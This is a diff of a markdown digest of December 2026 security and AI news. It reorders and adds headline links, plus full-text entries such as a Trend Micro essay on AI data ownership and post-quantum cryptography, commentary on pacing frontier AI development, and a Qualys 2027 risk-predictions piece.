+“Our goal is to help users get to done, even with very complex, long-range work that may take hours and days,” says Nate. To do that work, Computer gives users a choice of models, including GPT‑6 Astra and GPT‑6 Sol. Users can also have Computer select models for them, matching the level of intelligence to the demands of the task.
+
 ### [EY Survey: C-suites Prioritize AI Trust and Data Control Over Deployment Speed | EY - US](https://news.google.com/rss/articles/CBMiuwFBVV95cUxOdklJTEpzNC1WVnFYVnowYU5TZWxCNHpKbEFvaTVySHZ0OUJmaXY3VnMzSnczSFJla0xYaEZqamNVNHAtUXZObl9ienljZlZGaGxDYk5YVW5rYW9ULVhFNk1LemFyN1NWcEJpNFpLRTgtZjN4MWxJUGFWWDIybjF2UWlFNmNIUzFPTzFMRkIxSF8wUWZfUjdmLVhSYlNKenJiNG03S1VrWEM4VkQybmlrNERUV0ttNzRtSU1r?oc=5)
 2026-12-08 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
+
+### [AI Governance Tech Developer Singulr AI Commits To 100-Percent Channel Plan: Exclusive](https://news.google.com/rss/articles/CBMiugFBVV95cUxOVGREcUwxRkJ6TkJBd1JCNk1BbHNxc2hpRzdwMmdIOFlONmo5T1hhQTdaOHdBWXJHZW5FMkFBb1p1VWdzOHp6VWRYNTB6WVZiVklnYjNsTDBFT0s5T2RVTU9jazA1ZlV5YU5UOWVmRVJVR21zRUtLV0JpQ3AxOGNGS25YeEFVcnZVNUJrTG5MY1pRMTFYTzJMMTdMNnhCT3FzOTVWSllQb2lzTjRQb1lhQWdCanR2TFl1WGc?oc=5)
+2026-12-08 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
 
 ### [XDR Platforms for Startups: 10 Leading Options in 2027](https://news.google.com/rss/articles/CBMijAFBVV95cUxQWE9PNFdPUmVlM2dJbTAtNlQzOUxKZlBPTlVLN2x4czdxWlE4ODBkMTZNSVotVWY4UDR0emNNUk5rQThxTi1hcmxxbDJxbjgwVWhkNFRvT0F3bXZOaTRlMUh1NXE2Ti05b3drcUV3Mkd3WElBVFJEYUJ6RFpHSWltaFBtRi1QcXZOSnlDNQ?oc=5)
@@ -23332,6 +23804,10 @@ However, such efforts can not be done in isolation: engagement with China is a p
 The UK will be using its presidency of the G20 next year to promote its “AI for Good” agenda. That work appears to have already begun after King Charles announced the Dumfries House Principles on December 4.
 
 Drawn up in collaboration with Big Tech, the voluntary guidelines are designed to foster a human-centered approach to AI development built on safety, transparency and prudence.
+
+### [Top 10 Best Antivirus Software for Financial Services in 2027](https://news.google.com/rss/articles/CBMiekFVX3lxTFBPaTd6TGlZblY2UnJ3RzZNYXY4UmZ1ZzUtZV9GS0syNjdXdUtvOTNJRWFIWS11UDYwbGJ4OVFpWXFkUXBnSmlOWmZ6a1htbG1WdzU5eHZyZmpYbWx4VFpnV2RCb29oWlJ4dEFWRFVVMjZ0ZlYtNEpwdFBB0gF6QVVfeXFMUE9pN3pMaVluVjZScndHNk1hdjhSZnVnNS1lX0ZLSzI2N1d1S285M0lFYUhZLXVQNjBsYng5UWlZcWRRcGdKaU5aZnprWG1sbVZ3NTl4dnJmalhtbHhUWmdXZEJvb2haUnh0QVZEVVUyNnRmVi00SnB0UEE?oc=5)
+2026-12-07 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
 
 ### [Risky Bulletin: Tech giants abandon P256 cryptography as rumours swirl](https://risky.biz/RBNEWS643/)
 2026-12-07 · Risky Business News
@@ -26167,12 +26643,20 @@ Evidence: press · 3 sources · no text
 2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
+### [Booz Allen Hamilton (BAH) Stock Looks 30% Undervalued On Cash Flow](https://news.google.com/rss/articles/CBMimgFBVV95cUxOQkExUkQ0WWNOSWlQWjVNSzFRLWE4cEd4MnRvckxLWXhaX1ZQWGJrWnJ6QjFNb1VWalFJc3ZYenRKckM4QlZ0blpqQlpRM29nQldsZE5EWUFJcTEzMmNfYW5VZzdtS0UyVWpldlBSX1RZdFEzdkpXTjg5OW8tMFJMTktaZjV2ZmFVYU1lUHVWbzViNFZ2Mm1rd1RR?oc=5)
+2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
+
 ### [Top 10 risks in telecommunications 2027](https://news.google.com/rss/articles/CBMitwFBVV95cUxQeUZTcTFNSTA4S3JnWWNNTUNGcV9jLXdqYzFQRUFhR1Q1Qk8wQ29HWU91RmZnTTQtcl9rcU1uNzMydDhDRGZrc083cUJSYVd1RTl5V1NjSkFYT2hHaGU0aEh5dmtqRGFBR2k1b3cwNi1GYVNYQ1FPc2tPekZwVmZxZ2g3N2NDMlh1cVgwQWxKcF9iN29mcl9uUkdqdXlXdXpVekZBbG9VVUhiekx4cUxOSVQyY2tTR0U?oc=5)
 2026-12-04 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [For banks, post-quantum security presents huge risks](https://news.google.com/rss/articles/CBMilgFBVV95cUxON3VkZnVsZUc5WW9qLXNBWG1rYldjcFFRcS1JbWRUemFrbHZsSkI2RzNTNTR5M0JxRUw2Y3M3STdiMmx6MVdfUjdwQnNnSnU0NkY2T0VlNzdiUE5qUVpJX1lMdGp0U1p1QUNqNTZJZHN0b2ZfbDBmSDh5RW91cERrOGpmdXRnd1ZuWHM4WjB1NjlobzNuQ3c?oc=5)
 2026-12-04 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
+### [Booz Allen Hamilton beats out five to win $9M NIH NIAID Risk Management Support Services task on NEAT](https://news.google.com/rss/articles/CBMiwwFBVV95cUxQc2puSExJMnpndHQ4N2xNaEZTcW1pbWhzeXJQd1JfYUtQaGVuQXdweHJQcFZYcWhZQUlnZGxuODdzQ0dzTlNjRjRnZDMtNlNKUWtXRFJNLVBQQ0U5eWFuRnk3bVRGZFJDUWIxbEM4NkVNZk00ZlNmTnRKbHlubEtQS3pQY1BtSnFEamJuM084ck5KSlREOE81Qm5qQ2ZuZVJjcnZDYXdfY2FXV2Rxb2dPRVJTMXBtV01LdHZ1SmpYeXJfTkE?oc=5)
+2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
 ### [Alam Hussain named cybersecurity lead for Accenture in UK and Ireland](https://news.google.com/rss/articles/CBMiqwFBVV95cUxOMUcyUmxKNFctNHNzMnFYcTg0ZWtNd0I5SWxZQlhpbzgtVFYxWTJ3QlFob3FWZlg1cWJnTWF0ZTN3N2tQVEtFRkJPaThmczBLTGRvM3B5VUtMbXIxdnhXZEpxV09ydW9fdWhNZlFxZzNuT2NzLWd4U0hTNHpMTmR2TVF2OUx0ZHpSWmxEYXpFTVYwd3c0bUZrZzhDcDRNQ0lLNmp2SGxIZWNhSDjSAbABQVVfeXFMTUpZSWxDT3YtTnNqNUFCUEYxejZJR2N1YVJsS3VVcXpsRDRtRVpiVGRIM2hMc2FtaTItRFV1S2pqcFVxNmlFR0tQTzRHcGlpNHVZV0lDZHhkMm9lNXhSODY0cjBmUGd4V0czLXQ3TjRnb1gwWUJycHZfdXZLUDNoTWdvbDNnd0ZSMHdlcU5BSmhlYkV5Ui0xekFZdU1rSXV5Z1pqa3pkUlFwTFBnbDVtRzc?oc=5)
@@ -26312,6 +26796,164 @@ I agree with Jakub that recursive self-improvement—AI accelerating the develop
 A pacing regime will ultimately need to combine several measures and methods, to mitigate all these risks at the same time (and having embedded evaluators with employee-like access to audit developers’ measures and commitments is one of the most critical things we can do). The proposal in Dario’s recent essay, where AI companies would not use frontier-advancing internal models for research & development on AI capabilities for a set number of days after training, is a promising way of slowing the loop towards potentially dangerous outcomes. But this doesn’t obviate the need for good metrics: in fact, the two strategies could work together, with the delay providing companies more time to use safety and capabilities metrics to study their models.
 
 I’m grateful to Jakub and to OpenAI for advancing the conversation on pacing the frontier. I’m glad to add our data and arguments, and I look forward to continuing the discussion.
+
+### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
+2026-12-04 · Trend Micro SimplySecurity · TrendAI
+Evidence: first-party · single source · full text
+
+> Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to...
+
+I believe that the convergence of Post-Quantum Cryptography (PQC) and cryptographic key ownership represents potentially the biggest wave ever for the cybersecurity industry.
+
+Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to redefine the ownership of our most fundamental digital asset: data.
+
+AI Is a Baby That Eats Data
+
+AI is like a baby. But instead of consuming milk and food, AI consumes data to grow. The more data it consumes during its development, the more capable it can become. Data is its nutrition, its learning material, and the foundation of its intelligence.
+
+However, AI has not been inherently designed with a universal concept of data ownership. From its operational perspective, accessible data is potentially consumable data.
+
+It does not naturally distinguish between what belongs to me, what belongs to you, and what belongs to everyone.
+
+Putting on my philosopher’s hat, I would like to explore this problem from the perspective of the development of human consciousness.
+
+From “Me, Me, Me” to “Mine, Mine, Mine”
+
+“How does human consciousness develop?” If we observe the development of a baby, one of the earliest stages is the gradual discovery of the existence of the self.
+
+“Me, me, me.”
+
+The existence of “me” requires survival. So the baby eats, eats, and eats. As the baby grows, it begins to discover another dimension of existence: the boundary between itself and the external world.
+
+Remember the terrible twos?
+
+“Mine, mine, mine!”
+
+The emergence of the concept of “mine” represents an important milestone in human development. It is the beginning of understanding ownership, identity, and boundaries.
+
+But the next, and perhaps more important, lesson is understanding that not everything is mine.
+
+There is also “yours.”
+
+There is “ours.”
+
+And there are things that I cannot take without someone else’s permission. Understanding these boundaries is fundamental to living in a civilized society.
+
+I believe today’s AI is, metaphorically speaking, at the terrible twos. This is not a claim that AI possesses human consciousness, but an observation about its stage of development.
+
+It has an enormous appetite for data, yet it lacks a universally enforced understanding of ownership.
+
+Its behavior reflects the assumption:
+
+“If I can access it, I can consume it. It is mine, mine, mine.”
+
+Before AI Becomes Our Mother, We Must Become Its Mother
+
+Geoffrey Hinton has suggested that we should instill maternal instincts in AI, so that even when AI becomes more intelligent and powerful than human beings, it will continue to care for and protect humanity.
+
+I find this concept fascinating. However, I believe there is a fundamental step we must take first.
+
+Before we teach AI to become our mother, we must first become AI’s mother.
+
+As a mother teaches a child the boundaries between self and others, humanity must teach AI the boundaries of data ownership.
+
+We must teach AI that:
+
+The ability to access data does not mean ownership of that data.
+
+The ability to learn from data does not automatically confer the right to retain or reproduce it.
+
+Permission to use data for one purpose does not imply permission to use it for every purpose.
+
+Intelligence does not grant entitlement.
+
+These principles cannot depend solely on the goodwill of AI developers or the ethical training of AI models.
+
+They must be embedded into the architecture of our digital civilization.
+
+Every AI Agent Needs a Birth Certificate
+
+As we enter the era of autonomous AI agents, we need to establish a trusted identity for every agent.
+
+I call this an AI Agent Birth Certificate.
+
+Just as a human birth certificate establishes an individual’s identity and origin, an AI agent’s digital birth certificate should establish:
+
+Who created and registered the AI agent?
+
+Who owns, operates, or is accountable for it?
+
+On whose behalf is it acting?
+
+What data is it authorized to access?
+
+What is it permitted to do with that data?
+
+Who has the authority to revoke its permissions?
+
+This birth certificate would be anchored in a verifiable cryptographic identity and connected to enforceable authorization policies.
+
+AI agents should not be anonymous digital entities wandering around the cyber world, consuming information and executing transactions without accountability. They must become identifiable, accountable participants in a digital society. But establishing the identity of AI agents is only one half of the equation. The other half is establishing the ownership and usage rights of the data itself.
+
+PQC: A Historic Window of Opportunity
+
+The arrival of quantum computing is forcing the world to reconsider the cryptographic foundations of its digital infrastructure. Governments, enterprises, financial institutions, and technology companies will need to migrate from quantum-vulnerable public-key cryptography to post-quantum cryptography.
+
+Most people view this transition as a technical challenge: replacing old cryptographic algorithms with new ones.
+
+I see something much bigger.
+
+If we must rebuild the world’s cryptographic infrastructure anyway, why not simultaneously rebuild the world’s digital asset ownership infrastructure?
+
+Rather than simply replacing existing encryption and signature algorithms, we should use this opportunity to rethink the relationship between cryptographic keys, identity, ownership, and authorization.
+
+Imagine a digital architecture in which every significant digital asset has a verifiable ownership or rights record, every AI agent has an authenticated identity, and every interaction between the two is governed by enforceable permissions.
+
+PQC alone cannot establish legal ownership. Possession of a cryptographic key does not necessarily prove rightful ownership either. But quantum-resistant cryptography, combined with trusted identity, verified ownership records, secure key management, and authorization policies, could provide the technological foundation for such a system.
+
+The objective is not simply to make data harder to steal. It is to make the right to use data explicit, verifiable, enforceable, and auditable.
+
+From Cybersecurity to Digital Property Rights
+
+Throughout human history, the establishment of property rights has been one of the foundations of economic development. Land ownership, intellectual property, and financial asset ownership have enabled societies to build increasingly sophisticated economic systems.
+
+In the AI economy, data is becoming one of the most valuable productive assets. Yet its ownership and usage rights remain fragmented, ambiguous, and often difficult to enforce. Traditional cybersecurity has largely focused on protecting the confidentiality, integrity, and availability of information. The next generation of cybersecurity must expand its mission to include digital asset ownership, provenance, delegated authority, and accountability.
+
+The fundamental question of cybersecurity will evolve from:
+
+“How do we protect this data?”
+
+To:
+
+“Whose data is this, who has the right to use it, and under what conditions?”
+
+This is a profound transformation in the role of the cybersecurity industry. Cybersecurity could become not merely the guardian of digital infrastructure, but the foundation of digital property rights and trust in the AI economy.
+
+Teaching AI the Meaning of “Yours”
+
+Human civilization did not develop simply because human beings became more intelligent. It developed because we learned to establish boundaries, recognize ownership, respect the rights of others, and create systems of trust.
+
+AI must go through a similar process.
+
+We have spent the past decade teaching AI how to learn. We are now teaching AI how to reason. We are beginning to teach AI how to act. But perhaps the most important lesson we have yet to teach AI is the distinction between what is mine and what is yours.
+
+The convergence of AI agent identity, cryptographic key ownership, and post-quantum cryptography gives us a historic opportunity to institutionalize that distinction.
+
+PQC is the technological catalyst.
+
+AI agent identity is the mechanism for accountability.
+
+Data ownership is the foundation of the new digital civilization.
+
+And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
+
+### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
+2026-12-04 · OpenAI Blog
+Evidence: first-party · single source · full text
+
+> Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development
+
+Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development. Beyond supporting open enrollment and answering internal product and data questions, Pinecone generates meeting notes and agendas, helping teams prepare and stay on track. It also helps employees stay on top of code reviews and Slack messages.
 
 ### [Three Rules for Stopping ARTEX and Other Agentic Offensive Frameworks by Snehal Patel](https://www.vectra.ai/blog/three-rules-for-stopping-artex-and-other-agentic-offensive-frameworks)
 2026-12-04 · Vectra AI Blog · Vectra AI
@@ -26484,164 +27126,6 @@ Prevention is right and important, but you can only push it so far, because the 
 And one last thing. His team is ISO 27001 certified, so they are, as he put it, forced to improve. But what impressed me more is what he does voluntarily: he goes into team meetings across the business and tells people what really happened. That is how a culture starts.
 
 Thank you, Sascha, for the open conversation. To my fellow CISOs: which of these four would you sign, and where do you disagree? I am curious.
-
-### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
-2026-12-04 · Trend Micro SimplySecurity · TrendAI
-Evidence: first-party · single source · full text
-
-> Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to...
-
-I believe that the convergence of Post-Quantum Cryptography (PQC) and cryptographic key ownership represents potentially the biggest wave ever for the cybersecurity industry.
-
-Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to redefine the ownership of our most fundamental digital asset: data.
-
-AI Is a Baby That Eats Data
-
-AI is like a baby. But instead of consuming milk and food, AI consumes data to grow. The more data it consumes during its development, the more capable it can become. Data is its nutrition, its learning material, and the foundation of its intelligence.
-
-However, AI has not been inherently designed with a universal concept of data ownership. From its operational perspective, accessible data is potentially consumable data.
-
-It does not naturally distinguish between what belongs to me, what belongs to you, and what belongs to everyone.
-
-Putting on my philosopher’s hat, I would like to explore this problem from the perspective of the development of human consciousness.
-
-From “Me, Me, Me” to “Mine, Mine, Mine”
-
-“How does human consciousness develop?” If we observe the development of a baby, one of the earliest stages is the gradual discovery of the existence of the self.
-
-“Me, me, me.”
-
-The existence of “me” requires survival. So the baby eats, eats, and eats. As the baby grows, it begins to discover another dimension of existence: the boundary between itself and the external world.
-
-Remember the terrible twos?
-
-“Mine, mine, mine!”
-
-The emergence of the concept of “mine” represents an important milestone in human development. It is the beginning of understanding ownership, identity, and boundaries.
-
-But the next, and perhaps more important, lesson is understanding that not everything is mine.
-
-There is also “yours.”
-
-There is “ours.”
-
-And there are things that I cannot take without someone else’s permission. Understanding these boundaries is fundamental to living in a civilized society.
-
-I believe today’s AI is, metaphorically speaking, at the terrible twos. This is not a claim that AI possesses human consciousness, but an observation about its stage of development.
-
-It has an enormous appetite for data, yet it lacks a universally enforced understanding of ownership.
-
-Its behavior reflects the assumption:
-
-“If I can access it, I can consume it. It is mine, mine, mine.”
-
-Before AI Becomes Our Mother, We Must Become Its Mother
-
-Geoffrey Hinton has suggested that we should instill maternal instincts in AI, so that even when AI becomes more intelligent and powerful than human beings, it will continue to care for and protect humanity.
-
-I find this concept fascinating. However, I believe there is a fundamental step we must take first.
-
-Before we teach AI to become our mother, we must first become AI’s mother.
-
-As a mother teaches a child the boundaries between self and others, humanity must teach AI the boundaries of data ownership.
-
-We must teach AI that:
-
-The ability to access data does not mean ownership of that data.
-
-The ability to learn from data does not automatically confer the right to retain or reproduce it.
-
-Permission to use data for one purpose does not imply permission to use it for every purpose.
-
-Intelligence does not grant entitlement.
-
-These principles cannot depend solely on the goodwill of AI developers or the ethical training of AI models.
-
-They must be embedded into the architecture of our digital civilization.
-
-Every AI Agent Needs a Birth Certificate
-
-As we enter the era of autonomous AI agents, we need to establish a trusted identity for every agent.
-
-I call this an AI Agent Birth Certificate.
-
-Just as a human birth certificate establishes an individual’s identity and origin, an AI agent’s digital birth certificate should establish:
-
-Who created and registered the AI agent?
-
-Who owns, operates, or is accountable for it?
-
-On whose behalf is it acting?
-
-What data is it authorized to access?
-
-What is it permitted to do with that data?
-
-Who has the authority to revoke its permissions?
-
-This birth certificate would be anchored in a verifiable cryptographic identity and connected to enforceable authorization policies.
-
-AI agents should not be anonymous digital entities wandering around the cyber world, consuming information and executing transactions without accountability. They must become identifiable, accountable participants in a digital society. But establishing the identity of AI agents is only one half of the equation. The other half is establishing the ownership and usage rights of the data itself.
-
-PQC: A Historic Window of Opportunity
-
-The arrival of quantum computing is forcing the world to reconsider the cryptographic foundations of its digital infrastructure. Governments, enterprises, financial institutions, and technology companies will need to migrate from quantum-vulnerable public-key cryptography to post-quantum cryptography.
-
-Most people view this transition as a technical challenge: replacing old cryptographic algorithms with new ones.
-
-I see something much bigger.
-
-If we must rebuild the world’s cryptographic infrastructure anyway, why not simultaneously rebuild the world’s digital asset ownership infrastructure?
-
-Rather than simply replacing existing encryption and signature algorithms, we should use this opportunity to rethink the relationship between cryptographic keys, identity, ownership, and authorization.
-
-Imagine a digital architecture in which every significant digital asset has a verifiable ownership or rights record, every AI agent has an authenticated identity, and every interaction between the two is governed by enforceable permissions.
-
-PQC alone cannot establish legal ownership. Possession of a cryptographic key does not necessarily prove rightful ownership either. But quantum-resistant cryptography, combined with trusted identity, verified ownership records, secure key management, and authorization policies, could provide the technological foundation for such a system.
-
-The objective is not simply to make data harder to steal. It is to make the right to use data explicit, verifiable, enforceable, and auditable.
-
-From Cybersecurity to Digital Property Rights
-
-Throughout human history, the establishment of property rights has been one of the foundations of economic development. Land ownership, intellectual property, and financial asset ownership have enabled societies to build increasingly sophisticated economic systems.
-
-In the AI economy, data is becoming one of the most valuable productive assets. Yet its ownership and usage rights remain fragmented, ambiguous, and often difficult to enforce. Traditional cybersecurity has largely focused on protecting the confidentiality, integrity, and availability of information. The next generation of cybersecurity must expand its mission to include digital asset ownership, provenance, delegated authority, and accountability.
-
-The fundamental question of cybersecurity will evolve from:
-
-“How do we protect this data?”
-
-To:
-
-“Whose data is this, who has the right to use it, and under what conditions?”
-
-This is a profound transformation in the role of the cybersecurity industry. Cybersecurity could become not merely the guardian of digital infrastructure, but the foundation of digital property rights and trust in the AI economy.
-
-Teaching AI the Meaning of “Yours”
-
-Human civilization did not develop simply because human beings became more intelligent. It developed because we learned to establish boundaries, recognize ownership, respect the rights of others, and create systems of trust.
-
-AI must go through a similar process.
-
-We have spent the past decade teaching AI how to learn. We are now teaching AI how to reason. We are beginning to teach AI how to act. But perhaps the most important lesson we have yet to teach AI is the distinction between what is mine and what is yours.
-
-The convergence of AI agent identity, cryptographic key ownership, and post-quantum cryptography gives us a historic opportunity to institutionalize that distinction.
-
-PQC is the technological catalyst.
-
-AI agent identity is the mechanism for accountability.
-
-Data ownership is the foundation of the new digital civilization.
-
-And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
-
-### [Sierra completes 3 months of work in 2 days with Codex](https://openai.com/business/customer-stories/sierra-internal-ai-codex)
-2026-12-04 · OpenAI Blog
-Evidence: first-party · single source · full text
-
-> Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development
-
-Teams across Sierra now rely on Pinecone, including go-to-market, HR, finance, and agent development. Beyond supporting open enrollment and answering internal product and data questions, Pinecone generates meeting notes and agendas, helping teams prepare and stay on track. It also helps employees stay on top of code reviews and Slack messages.
 
 ### [Step one of post-quantum cryptography migration is knowing what you're running](https://www.sysdig.com/blog/step-one-of-post-quantum-migration-is-knowing-what-youre-running)
 2026-12-04 · Falco / Sysdig Blog · Falco / Sysdig
@@ -27595,20 +28079,6 @@ If you run Sentinel today, adding Delinea gives you two things at once. The Deli
 
 The Delinea Platform Sentinel Solution is available now in the Microsoft Sentinel content hub and the Microsoft Marketplace. It’s also listed in the Microsoft Intelligent Security Association (MISA) Member Catalog. Setup guidance is in the Delinea documentation.
 
-### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
-2026-12-03 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · full text
-
-> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
-
-Zhuoran Yang
-
-Amin Karbasi
-
-Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
-
-Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
-
 ### [The Journey from Active Military Service to Cisco](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/the-journey-from-active-military-service-to-cisco.html?source=rss)
 2026-12-03 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · full text
@@ -27671,8 +28141,22 @@ Related links
 
 Military and Veterans Careers at Cisco
 
+### [AI Just Stress-Tested Post-Quantum Cryptography. Don’t Pause. Accelerate.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/ai-just-stress-tested-post-quantum-cryptography-don-t-pause-accelerate.html?source=rss)
+2026-12-03 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · full text
+
+> Zhuoran Yang Amin Karbasi Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents...
+
+Zhuoran Yang
+
+Amin Karbasi
+
+Sec-ACE: Measuring What Cybersecurity Agents Can Actually Do
+
+Security Agent’s Capability Exam: An open benchmark for evaluating autonomous agents across security analysis, exploitation, defense, and vulnerability remediation. Today, Cisco Foundation AI is releasing Sec-ACE, an open benchmark that tests.....
+
 ### [Project Quantum Leap: Cloudflare will be fully post-quantum in 2027](https://blog.cloudflare.com/project-quantum-leap/)
-2026-12-03 · Cloudflare Security · Cloudflare
+2026-12-03 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Our first blog post on post-quantum encryption, announcing open-source post-quantum code, dates to 2017
@@ -27991,16 +28475,6 @@ The 2026 midterms gave us our clearest look yet at how people use Claude during 
 
 This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
 
-### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
-2026-12-03 · Okta Blog · Okta
-Evidence: first-party · 10 sources · full text
-
-> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
-
-Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
-
-Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
-
 ### [Understanding the business value of Claude Code](https://claude.com/resources/articles/understanding-the-business-value-of-claude-code)
 2026-12-03 · Claude Blog · Anthropic
 Evidence: first-party · single source · full text
@@ -28038,6 +28512,16 @@ Check out the full report, here (opens in new tab), and a report snapshot, here.
 We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
 
 Get started with Claude Code for Enterprise (opens in new tab) today.
+
+### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
+2026-12-03 · Okta Blog · Okta
+Evidence: first-party · 10 sources · full text
+
+> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
+
+Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
+
+Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
 
 ### [Kubernetes 1.38 - New security features](https://www.sysdig.com/blog/kubernetes-1-38-new-security-features)
 2026-12-03 · Falco / Sysdig Blog · Falco / Sysdig
@@ -28519,174 +29003,6 @@ Next time you work with an agent, run /security-review in the Copilot app, Copil
 
 The post How do you build securely when AI is writing more of the code? appeared first on The GitHub Blog.
 
-### [Cybersecurity Predictions for 2027: Speed and Proof Redefine Cyber Risk](https://blog.qualys.com/product-tech/2026/12/02/cybersecurity-predictions-2027-speed-and-proof)
-2026-12-02 · Qualys Blog · Qualys
-Evidence: first-party · single source · full text
-
-> Boards will stop asking how many critical vulnerabilities exist and start asking how long exploitable exposures survive
-
-Key Takeaways
-
-Tempo replaces volume. Boards will stop asking how many critical vulnerabilities exist and start asking how long exploitable exposures survive.
-
-AI is changing exploitation, not just discovery. Expect fewer new zero-days and much faster weaponization of known ones.
-
-Response has to happen at machine speed. Security, IT, and operations teams will converge around a shared view of risk through unified risk operations.
-
-Critical infrastructure faces a widening gap. Operators need clear agreement on what is at risk, who owns the fix, and how to verify it.
-
-Everyone wants proof. Insurers, federal customers, and buyers will reward organizations and providers that can show measurable risk reduction.
-
-The organizations that thrive will be calm ones. They will measure exposure in time and money, govern AI agents like staff, and own every risk they accept.
-
-The 1,400-CVE Tuesday
-
-Imagine a Tuesday that brings 1,400 new CVEs. For some security teams, that day means a scramble: triage calls, spreadsheets, and late-night debates over which systems to patch first. For others, it is just another Tuesday.
-
-The difference between those two teams is the story of 2027. Finding vulnerabilities is no longer the hard part. Frontier AI has made discovery faster for everyone, attackers included. What matters now is how quickly an organization can fix what is exploitable, and whether it can prove the fix worked.
-
-We asked Qualys experts across risk technology, threat research, technology alliances, and security leadership what the year ahead holds. Their answers point to two forces that will shape cyber risk in 2027: speed and proof.
-
-Attackers are now outpacing human-scale remediation. See the data behind the shift in the Qualys TRU report, The Broken Physics of Remediation.
-
-Prediction 1: Volume Stops Being News, and Tempo Becomes the Risk
-
-Expert Prediction
-
-“Boards will stop asking ‘how many criticals?’ They will ask how long a reachable, exploitable exposure survives. Call it exposure half-life. Organizations will count fixes, not CVEs, because a single fix can close multiple identifiers.
-
-The attack path becomes the unit of risk. Mature quantification will price risk per path, not per asset or CVE. Risk appetite will read ‘zero externally reachable paths to crown jewels.’ Path count becomes the cyber equivalent of credit exposure, and the board cyber committee starts to look like a credit committee.
-
-By late 2027, the state will often warn you about your own exposure before your vendor does. The norm becomes ‘patch or explain.’ Sit on a known, reachable exposure for months, and you justify it in writing to a regulator, an insurer, or a plaintiff.”
-
-– Ivan Milenkovic, Vice President, Cyber Risk Technology, Qualys
-
-Why It Matters
-
-A vulnerability count tells a board how busy the security team is. It says very little about how exposed the business is. Exposure half-life changes the question to one every executive understands: how long are we open to attack on the paths that lead to what matters most?
-
